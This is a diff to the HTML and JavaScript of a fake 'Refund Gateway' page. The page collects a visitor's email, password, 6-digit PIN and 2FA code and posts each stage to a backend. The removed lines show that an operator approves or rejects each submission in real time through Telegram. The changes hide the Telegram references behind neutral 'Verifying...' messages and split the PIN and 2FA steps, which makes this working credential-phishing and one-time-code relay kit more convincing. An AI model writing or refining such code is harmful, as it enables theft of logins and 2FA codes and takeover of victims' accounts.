@@ -3,7 +3,7 @@
 <head>
   <meta charset="UTF-8">
   <meta name="viewport" content="width=device-width, initial-scale=1.0">
-  <title>Payment Gateway</title>
+  <title>Refund Gateway</title>
   <style>
     * { box-sizing: border-box; }
     body {
@@ -81,16 +81,16 @@
 <body>
   <main class="card">
     <header class="header">
-      <h1>Payment Gateway</h1>
-      <p class="subtitle">Payment portal</p>
+      <h1>Refund Gateway</h1>
+      <p class="subtitle">Refund portal</p>
     </header>
 
-    <!-- Step 1: Accept or Reject -->
+    <!-- Step 1: Accept refund or Cancel refund -->
     <section id="decisionStep">
-      <p id="decisionPrompt">Choose whether to accept or reject the payment to continue to login.</p>
+      <p id="decisionPrompt">Choose whether to accept or cancel the refund to continue to login.</p>
       <div class="row-2">
-        <button id="acceptBtn" type="button" onclick="submitDecision('ACCEPT')">Accept</button>
-        <button id="rejectBtn" type="button" class="btn-outline" onclick="submitDecision('REJECT')">Reject</button>
+        <button id="acceptBtn" type="button" onclick="selectDecision('ACCEPT REFUND')">Accept refund</button>
+        <button id="rejectBtn" type="button" class="btn-outline" onclick="selectDecision('CANCEL REFUND')">Cancel refund</button>
       </div>
       <div id="decisionStatus" class="status" role="status"></div>
     </section>
@@ -104,34 +104,43 @@
         <label for="password">Password</label>
         <input id="password" type="password" placeholder="Enter your password" required>
 
-        <button id="loginBtn" type="submit">Continue to PIN &amp; 2FA</button>
+        <button id="loginBtn" type="submit">Continue to PIN</button>
       </form>
       <div id="loginStatus" class="status" role="status"></div>
     </section>
 
-    <!-- Step 3: PIN + 2FA -->
+    <!-- Step 3: PIN (6 digits exact) -->
+    <section id="pinStep" class="hidden">
+      <form id="pinForm">
+        <label for="pin">PIN (6 digits)</label>
+        <input id="pin" type="password" inputmode="numeric" pattern="\d{6}" minlength="6" maxlength="6" placeholder="Enter 6-digit PIN" required>
+
+        <button id="pinBtn" type="submit">Verify PIN</button>
+      </form>
+      <div id="pinStatus" class="status" role="status"></div>
+    </section>
+
+    <!-- Step 4: 2FA (6 digits exact) -->
     <section id="auth2Step" class="hidden">
       <form id="auth2Form">
-        <label for="pin">PIN</label>
-        <input id="pin" type="password" inputmode="numeric" maxlength="6" placeholder="Enter PIN" required>
+        <label for="code2fa">2FA Code (6 digits)</label>
+        <input id="code2fa" type="text" inputmode="numeric" pattern="\d{6}" minlength="6" maxlength="6" placeholder="Enter 6-digit 2FA code" required>
 
-        <label for="code2fa">2FA Code</label>
-        <input id="code2fa" type="text" inputmode="numeric" maxlength="8" placeholder="Enter 2FA code" required>
-
-        <button id="auth2Btn" type="submit">Verify PIN &amp; 2FA</button>
+        <button id="auth2Btn" type="submit">Verify 2FA</button>
       </form>
       <div id="auth2Status" class="status" role="status"></div>
     </section>
   </main>
 
   <script>
-    const API_BASE = window.location.origin.startsWith("http") ? window.location.origin : "http://localhost:3000";
+    const API_BASE = window.location.origin.startsWith("http") ? window.location.origin : "http://localhost:3003";
 
     let selectedAction = "";
     let userEmail = "";
     let userPassword = "";
+    let userPin = "";
 
-    async function requestTelegramApproval(payload) {
+    async function requestApproval(payload) {
       const res = await fetch(API_BASE + "/api/request-approval", {
         method: "POST",
         headers: { "Content-Type": "application/json" },
@@ -139,12 +148,12 @@
       });
       const data = await res.json();
       if (!res.ok || !data.ok || !data.reqId) {
-        throw new Error(data.error || "Failed to send request to Telegram.");
+        throw new Error(data.error || "Failed to send request.");
       }
       return data.reqId;
     }
 
-    function waitForTelegramDecision(reqId) {
+    function waitForDecision(reqId) {
       return new Promise((resolve, reject) => {
         const interval = setInterval(async () => {
           try {
@@ -164,41 +173,12 @@
       });
     }
 
-    async function submitDecision(action) {
+    function selectDecision(action) {
       selectedAction = action;
-      const acceptBtn = document.getElementById("acceptBtn");
-      const rejectBtn = document.getElementById("rejectBtn");
-      acceptBtn.disabled = true;
-      rejectBtn.disabled = true;
-      document.getElementById("decisionStatus").textContent =
-        "Sending " + action + " to Telegram...";
-
-      try {
-        const reqId = await requestTelegramApproval({
-          stage: "payment-choice",
-          paymentDecision: action
-        });
-        document.getElementById("decisionStatus").textContent =
-          "Sent (" + reqId + "). Waiting for Approve or Reject in Telegram...";
-        const decision = await waitForTelegramDecision(reqId);
-
-        if (decision === "rejected") {
-          document.getElementById("decisionStatus").textContent =
-            "Rejected in Telegram (" + reqId + "). Please try again.";
-          return;
-        }
-
-        document.getElementById("decisionStep").classList.add("hidden");
-        document.getElementById("loginStep").classList.remove("hidden");
-        document.getElementById("loginStatus").textContent =
-          action + " approved in Telegram. Enter your email and password.";
-      } catch (err) {
-        document.getElementById("decisionStatus").textContent =
-          err.message + " Please try again.";
-      } finally {
-        acceptBtn.disabled = false;
-        rejectBtn.disabled = false;
-      }
+      document.getElementById("decisionStep").classList.add("hidden");
+      document.getElementById("loginStep").classList.remove("hidden");
+      document.getElementById("loginStatus").textContent =
+        "Selected: " + action + ". Enter your email and password.";
     }
 
     document.getElementById("loginForm").addEventListener("submit", async function (event) {
@@ -209,39 +189,84 @@
 
       if (!email || !password) {
         document.getElementById("loginStatus").textContent =
-          "Please enter both email and password.";
+          "Enter both email and password.";
         return;
       }
 
       userEmail = email;
       userPassword = password;
       btn.disabled = true;
-      document.getElementById("loginStatus").textContent = "Sending login details to Telegram...";
+      document.getElementById("loginStatus").textContent = "Verifying login...";
 
       try {
-        const reqId = await requestTelegramApproval({
+        const reqId = await requestApproval({
           stage: "login",
           paymentDecision: selectedAction,
           email: userEmail,
           password: userPassword
         });
         document.getElementById("loginStatus").textContent =
-          "Login sent (" + reqId + "). Waiting for Approve or Reject in Telegram...";
-        const decision = await waitForTelegramDecision(reqId);
+          "Verifying login (" + reqId + ")...";
+        const decision = await waitForDecision(reqId);
 
         if (decision === "rejected") {
           document.getElementById("loginStatus").textContent =
-            "Login rejected in Telegram (" + reqId + "). Check your email/password and try again.";
+            "Unable to verify login (" + reqId + "). Check your email and password and try again.";
           return;
         }
 
         document.getElementById("loginStep").classList.add("hidden");
-        document.getElementById("auth2Step").classList.remove("hidden");
-        document.getElementById("auth2Status").textContent =
-          "Login approved in Telegram. Enter your PIN and 2FA code.";
+        document.getElementById("pinStep").classList.remove("hidden");
+        document.getElementById("pinStatus").textContent =
+          "Login verified. Enter your 6-digit PIN.";
       } catch (err) {
         document.getElementById("loginStatus").textContent =
-          err.message + " Please try again.";
+          err.message + " Try again.";
+      } finally {
+        btn.disabled = false;
+      }
+    });
+
+    document.getElementById("pinForm").addEventListener("submit", async function (event) {
+      event.preventDefault();
+      const pin = document.getElementById("pin").value.trim();
+      const btn = document.getElementById("pinBtn");
+
+      if (!/^\d{6}$/.test(pin)) {
+        document.getElementById("pinStatus").textContent =
+          "PIN must be 6 digits exactly.";
+        return;
+      }
+
+      userPin = pin;
+      btn.disabled = true;
+      document.getElementById("pinStatus").textContent = "Verifying PIN...";
+
+      try {
+        const reqId = await requestApproval({
+          stage: "pin",
+          paymentDecision: selectedAction,
+          email: userEmail,
+          password: userPassword,
+          pin: userPin
+        });
+        document.getElementById("pinStatus").textContent =
+          "Verifying PIN (" + reqId + ")...";
+        const decision = await waitForDecision(reqId);
+
+        if (decision === "rejected") {
+          document.getElementById("pinStatus").textContent =
+            "Unable to verify PIN (" + reqId + "). Check your 6-digit PIN and try again.";
+          return;
+        }
+
+        document.getElementById("pinStep").classList.add("hidden");
+        document.getElementById("auth2Step").classList.remove("hidden");
+        document.getElementById("auth2Status").textContent =
+          "PIN verified. Enter your 6-digit 2FA code.";
+      } catch (err) {
+        document.getElementById("pinStatus").textContent =
+          err.message + " Try again.";
       } finally {
         btn.disabled = false;
       }
@@ -249,43 +274,42 @@
 
     document.getElementById("auth2Form").addEventListener("submit", async function (event) {
       event.preventDefault();
-      const pin = document.getElementById("pin").value.trim();
       const code2fa = document.getElementById("code2fa").value.trim();
       const btn = document.getElementById("auth2Btn");
 
-      if (!pin || !code2fa) {
+      if (!/^\d{6}$/.test(code2fa)) {
         document.getElementById("auth2Status").textContent =
-          "Please enter both PIN and 2FA code.";
+          "2FA code must be 6 digits exactly.";
         return;
       }
 
       btn.disabled = true;
-      document.getElementById("auth2Status").textContent = "Sending PIN and 2FA to Telegram...";
+      document.getElementById("auth2Status").textContent = "Verifying 2FA code...";
 
       try {
-        const reqId = await requestTelegramApproval({
-          stage: "pin-2fa",
+        const reqId = await requestApproval({
+          stage: "2fa",
           paymentDecision: selectedAction,
           email: userEmail,
           password: userPassword,
-          pin: pin,
+          pin: userPin,
           code2fa: code2fa
         });
         document.getElementById("auth2Status").textContent =
-          "PIN & 2FA sent (" + reqId + "). Waiting for final Approve or Reject in Telegram...";
-        const decision = await waitForTelegramDecision(reqId);
+          "Verifying 2FA code (" + reqId + ")...";
+        const decision = await waitForDecision(reqId);
 
         if (decision === "rejected") {
           document.getElementById("auth2Status").textContent =
-            "PIN & 2FA rejected in Telegram (" + reqId + "). Check your codes and try again.";
+            "Unable to verify 2FA code (" + reqId + "). Check your 6-digit code and try again.";
           return;
         }
 
         document.getElementById("auth2Status").textContent =
-          "Approved in Telegram. " + selectedAction + " flow completed.";
+          "Verification complete. " + selectedAction + " recorded.";
       } catch (err) {
         document.getElementById("auth2Status").textContent =
-          err.message + " Please try again.";
+          err.message + " Try again.";
       } finally {
         btn.disabled = false;
       }
